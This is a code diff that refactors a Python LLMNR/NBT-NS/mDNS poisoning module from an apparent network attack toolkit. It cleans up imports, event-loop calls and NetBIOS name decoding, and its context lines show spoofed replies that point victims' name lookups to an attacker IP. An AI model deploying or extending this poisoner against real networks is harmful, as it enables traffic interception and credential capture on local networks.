@@ -18,16 +18,13 @@ References:
 from __future__ import annotations
 
 import asyncio
-import hashlib
-import hmac
-import os
 import struct
 import time
-from typing import Dict, List, Optional, TYPE_CHECKING
+from typing import TYPE_CHECKING, List, Optional
 
+from rich import box
 from rich.console import Console
 from rich.table import Table
-from rich import box
 
 if TYPE_CHECKING:
     from core.session import Session
@@ -102,17 +99,17 @@ class LLMNRPoisoner:
     # ── Public API ─────────────────────────────────────────────────────────
 
     async def start(self) -> None:
-        self._loop = asyncio.get_event_loop()
+        self._loop = asyncio.get_running_loop()
         s = self.session
         iface = s.iface
 
         if "llmnr_nbt" not in s.attacks_run:
             s.attacks_run.append("llmnr_nbt")
 
-        console.print(f"\n  [bold magenta]LLMNR/NBT-NS Poisoner[/bold magenta]")
+        console.print("\n  [bold magenta]LLMNR/NBT-NS Poisoner[/bold magenta]")
         console.print(f"  Interface:   [white]{iface}[/white]")
         console.print(f"  Attacker IP: [white]{s.attacker_ip}[/white]")
-        console.print(f"  Protocols:   LLMNR (UDP 5355) + NBT-NS (UDP 137) + mDNS (UDP 5353)\n")
+        console.print("  Protocols:   LLMNR (UDP 5355) + NBT-NS (UDP 137) + mDNS (UDP 5353)\n")
 
         try:
             from scapy.all import AsyncSniffer
@@ -153,13 +150,10 @@ class LLMNRPoisoner:
 
     async def _dispatch(self, pkt) -> None:
         try:
-            from scapy.all import UDP, DNS, DNSQR
+            from scapy.all import UDP
             if not pkt.haslayer(UDP):
                 return
-            sport = pkt[UDP].sport
             dport = pkt[UDP].dport
-            sport = pkt["UDP"].sport  # source port of sender
-            dport = pkt["UDP"].dport
 
             if dport == LLMNR_PORT:
                 await self._handle_llmnr(pkt)
@@ -175,7 +169,7 @@ class LLMNRPoisoner:
     async def _handle_llmnr(self, pkt) -> None:
         """Respond to LLMNR query with attacker IP."""
         try:
-            from scapy.all import IP, UDP, DNS, DNSQR, DNSRR, send
+            from scapy.all import DNS, DNSQR
 
             if not pkt.haslayer(DNS) or not pkt.haslayer(DNSQR):
                 return
@@ -197,7 +191,7 @@ class LLMNRPoisoner:
             )
             self.session.log_event(f"LLMNR: {src_ip} queried '{hostname}'")
 
-            loop = asyncio.get_event_loop()
+            loop = asyncio.get_running_loop()
             await loop.run_in_executor(
                 None, self._send_llmnr_response, pkt, hostname, src_ip
             )
@@ -207,7 +201,7 @@ class LLMNRPoisoner:
 
     def _send_llmnr_response(self, pkt, hostname: str, src_ip: str) -> None:
         try:
-            from scapy.all import IP, UDP, DNS, DNSQR, DNSRR, send
+            from scapy.all import DNS, DNSRR, IP, UDP, send
 
             dns_in = pkt["DNS"]
             response = (
@@ -235,7 +229,6 @@ class LLMNRPoisoner:
     async def _handle_nbtns(self, pkt) -> None:
         """Respond to NBT-NS query with attacker IP."""
         try:
-            from scapy.all import IP, UDP, Raw, send
 
             raw = bytes(pkt["Raw"]) if pkt.haslayer("Raw") else b""
             if len(raw) < 12:
@@ -261,7 +254,7 @@ class LLMNRPoisoner:
             )
             self.session.log_event(f"NBT-NS: {src_ip} queried '{hostname}'")
 
-            loop = asyncio.get_event_loop()
+            loop = asyncio.get_running_loop()
             await loop.run_in_executor(
                 None, self._send_nbtns_response, pkt, txid, hostname, src_ip
             )
@@ -283,7 +276,9 @@ class LLMNRPoisoner:
                 for i in range(0, 32, 2):
                     c = ((encoded[i] - 0x41) << 4) | (encoded[i + 1] - 0x41)
                     decoded += chr(c)
-                return decoded.rstrip().rstrip("\x00")
+                # NetBIOS names are space-padded to 15 chars with a 16th
+                # suffix byte; strip trailing spaces and NUL/suffix bytes.
+                return decoded.rstrip(" \x00").rstrip()
         except Exception:
             pass
         return "unknown"
@@ -336,7 +331,7 @@ class LLMNRPoisoner:
     async def _handle_mdns(self, pkt) -> None:
         """Respond to mDNS query with attacker IP (Bonjour/Avahi poisoning)."""
         try:
-            from scapy.all import IP, UDP, DNS, DNSQR, DNSRR, send
+            from scapy.all import DNS, DNSQR
 
             if not pkt.haslayer(DNS) or not pkt.haslayer(DNSQR):
                 return
@@ -360,7 +355,7 @@ class LLMNRPoisoner:
             )
             self.session.stats.llmnr_answered += 1
 
-            loop = asyncio.get_event_loop()
+            loop = asyncio.get_running_loop()
             await loop.run_in_executor(
                 None, self._send_mdns_response, pkt, hostname, src_ip
             )
@@ -370,9 +365,8 @@ class LLMNRPoisoner:
 
     def _send_mdns_response(self, pkt, hostname: str, src_ip: str) -> None:
         try:
-            from scapy.all import IP, UDP, DNS, DNSQR, DNSRR, send
+            from scapy.all import DNS, DNSRR, IP, UDP, send
 
-            dns_in = pkt["DNS"]
             response = (
                 IP(dst=MDNS_MCAST_ADDR, src=self.session.attacker_ip)
                 / UDP(dport=MDNS_PORT, sport=MDNS_PORT)
